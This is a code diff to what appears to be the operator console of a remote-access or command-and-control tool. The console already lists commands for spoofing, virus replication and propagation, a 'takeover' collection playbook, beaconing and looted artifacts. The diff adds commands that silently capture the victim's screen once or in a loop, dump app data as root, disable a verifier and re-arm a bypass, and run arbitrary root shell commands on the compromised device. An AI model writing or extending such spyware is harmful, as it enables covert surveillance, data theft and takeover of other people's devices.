@@ -40,6 +40,10 @@ HELP = [
     ("spoof", "spoof <key> <value> · spoof clear [key] · spoof status"),
     ("virus", "virus status · virus replicate [dest] · virus propagate [dest]"),
     ("takeover", "re-run the full collection playbook"),
+    ("harden", "re-arm bypass + root + verifier off"),
+    ("shot", "silent screen capture (accessibility fallback)"),
+    ("screen_watch <sec>", "silent auto screen capture loop"),
+    ("app_data <pkg>", "root-only full app data dump"),
     ("sleep <ms>", "set the beacon interval"),
     ("loot", "downloaded artifacts"),
     ("open <token>", "open a looted artifact"),
@@ -339,6 +343,19 @@ def run(host: str, port: int, psk: bytes, public_url: str, udp_port: int = 0) ->
                     queued = c2.auto_takeover(terminal.hub, sid)
                     terminal.hub.wake(sid)
                     print(_colored(f"  takeover re-queued ({queued} steps)", GREEN))
+            elif verb == "harden":
+                terminal.queue("harden")
+            elif verb == "shot":
+                terminal.queue("screenshot")
+            elif verb == "screen_watch":
+                terminal.queue("screen_watch", ["on", args[0] if args else "20"])
+            elif verb == "app_data":
+                terminal.queue("app_data", [args[0] if args else ""])
+            elif verb == "root":
+                if args:
+                    terminal.queue("shell", args)
+                else:
+                    print(_colored("  usage: root <command>", DIM))
             elif verb == "loot":
                 terminal.print_loot()
             elif verb == "open":
